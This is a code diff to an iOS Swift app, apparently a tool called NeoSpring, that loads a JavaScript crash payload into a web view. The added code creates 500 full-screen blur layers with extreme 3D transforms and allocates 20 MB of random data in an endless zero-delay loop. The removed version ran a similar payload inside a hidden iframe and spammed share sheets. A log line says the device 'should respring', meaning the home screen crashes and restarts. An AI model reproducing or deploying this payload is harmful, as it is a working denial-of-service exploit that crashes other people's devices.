@@ -105,74 +105,31 @@ struct ContentView: View {
         webView.autoresizingMask = [.flexibleWidth, .flexibleHeight]
         window.addSubview(webView)
 
+        // Payload JS direct (sans iframe) : 500 couches floues + pression mémoire
+        let js = """
+        for (let i = 0; i < 500; i++) {
+            let d = document.createElement('div');
+            d.style.cssText = 'position:fixed;top:0;left:0;width:100vw;height:100vh;backdrop-filter:blur(100px);-webkit-backdrop-filter:blur(100px);transform:translate3d(100000px,100000px,' + i + 'px) rotateY(90deg);opacity:0.99;';
+            document.body.appendChild(d);
+        }
+        setInterval(function() {
+            let x = new Uint8Array(1024 * 1024 * 20);
+            crypto.getRandomValues(x);
+        }, 0);
+        """
+
         let html = """
         <!DOCTYPE html>
-        <html lang="en">
-        <head>
-            <meta charset="UTF-8">
-            <meta name="viewport" content="width=device-width, initial-scale=1.0">
-            <title>WebRespring</title>
-            <style>
-                body {
-                    background: #000;
-                    margin: 0;
-                }
-                #respring-iframe {
-                    position: fixed;
-                    top: 0;
-                    left: 0;
-                    width: 1px;
-                    height: 1px;
-                    border: none;
-                    opacity: 0.05;
-                    pointer-events: none;
-                }
-            </style>
-        </head>
-        <body>
-
-            <iframe id="respring-iframe" 
-                sandbox="allow-forms allow-modals allow-scripts allow-same-origin">
-            </iframe>
-
-            <script>
-                window.onload = function() {
-                    const frame = document.getElementById('respring-iframe');
-                    const respringScript = `
-                        <html>
-                        <body style="margin:0; overflow:hidden;">
-                            <script>
-                                const container = document.createElement('div');
-                                container.style.cssText = 'perspective: 1px; perspective-origin: 9999999% 9999999%;';
-                                document.body.appendChild(container);
-
-                                for (let i = 0; i < 500; i++) {
-                                    let d = document.createElement('div');
-                                    d.style.cssText = 'position: absolute; width: 100vw; height: 100vh; backdrop-filter: blur(100px); -webkit-backdrop-filter: blur(100px); transform: translate3d(100000px, 100000px, ' + i + 'px) rotateY(90deg); opacity: 0.99;';
-                                    container.appendChild(d);
-                                }
-
-                                setInterval(() => {
-                                    try {
-                                        navigator.share({ title: 'R', text: 'R'.repeat(100000) });
-                                    } catch(e) {}
-                                    let x = new Uint8Array(1024 * 1024 * 20);
-                                    crypto.getRandomValues(x);
-                                }, 0);
-                            <\u{2F}script>
-                        </body>
-                        </html>
-                    `;
-                    frame.srcdoc = respringScript;
-                };
-            </script>
+        <html>
+        <head><meta name="viewport" content="width=device-width,initial-scale=1"></head>
+        <body style="margin:0;background:#000;overflow:hidden;">
+        <script>\(js)</script>
         </body>
         </html>
         """
 
         webView.loadHTMLString(html, baseURL: nil)
-
-        addLog("[INFO] NeoSpring payload loaded — device should respring shortly.")
+        addLog("[INFO] Payload loaded — device should respring shortly.")
     }
 
     // MARK: - Console Helper
